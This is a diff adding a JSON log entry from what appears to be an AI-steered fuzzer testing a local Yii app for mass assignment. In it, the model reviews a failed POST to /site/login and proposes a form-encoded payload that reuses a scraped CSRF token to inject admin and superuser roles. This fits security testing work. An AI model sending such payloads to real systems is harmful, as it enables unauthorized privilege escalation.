@@ -1,0 +1,22 @@
+{
+  "call": 43,
+  "tag": "phase3-feedback-massassign-33-1",
+  "system": "You steer a black-box logic fuzzer. Given the goal and the last response, decide if it is anomalous and propose the NEXT mutation to try. Respond with JSON.",
+  "user": "Goal: Create object at /site/login with unsolicited roles=['admin', 'superuser'].\nVuln class: mass_assignment\nLast request: POST http://localhost:9067/site/login\nLast request body: {'email': 'x', 'roles': ['admin', 'superuser']}\nResponse status: 200\nResponse body (truncated): <!DOCTYPE html>\n<html lang=\"en-US\">\n<head>\n    <meta charset=\"UTF-8\">\n    <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n        <title>My Yii Application</title>\n    <meta name=\"csrf-param\" content=\"_csrf-frontend\">\n<meta name=\"csrf-token\" content=\"OXRjF36RcAOfLojEjNzJSUefNHP6GUE8LWyvEC0RWh9bJA0uDstAa_1H26C0pqF5dq9GGbxGeGpJFM1obGg3Zg==\">\n\n<link href=\"/build/app.css?v=1796097382\" rel=\"stylesheet\"></head>\n<body>\n\n<div class=\"wrap\">\n    <nav id=\"w2\" class=\"navbar-expand-lg navbar-dark bg-dark fixed-top navbar\">\n<div \nIteration 1/5. If this is not a success, propose a different value/field. Set stop=true if no further mutation is promising.",
+  "response": {
+    "anomaly": false,
+    "reason": "Response returned the login page HTML (200) with a CSRF token, indicating the request was not processed as JSON/object creation. The POST was likely rejected due to missing CSRF token and the endpoint rendered the login form rather than creating an object. No evidence of mass assignment success.",
+    "next_value": {
+      "_csrf-frontend": "OXRjF36RcAOfLojEjNzJSUefNHP6GUE8LWyvEC0RWh9bJA0uDstAa_1H26C0pqF5dq9GGbxGeGpJFM1obGg3Zg==",
+      "LoginForm[email]": "x@test.com",
+      "LoginForm[roles][0]": "admin",
+      "LoginForm[roles][1]": "superuser"
+    },
+    "next_field": {
+      "name": "LoginForm[roles]",
+      "note": "Yii typically nests form fields under ModelName[field]; include CSRF token and try form-encoded mass assignment into the model attribute array."
+    },
+    "stop": false
+  },
+  "meta": {}
+}
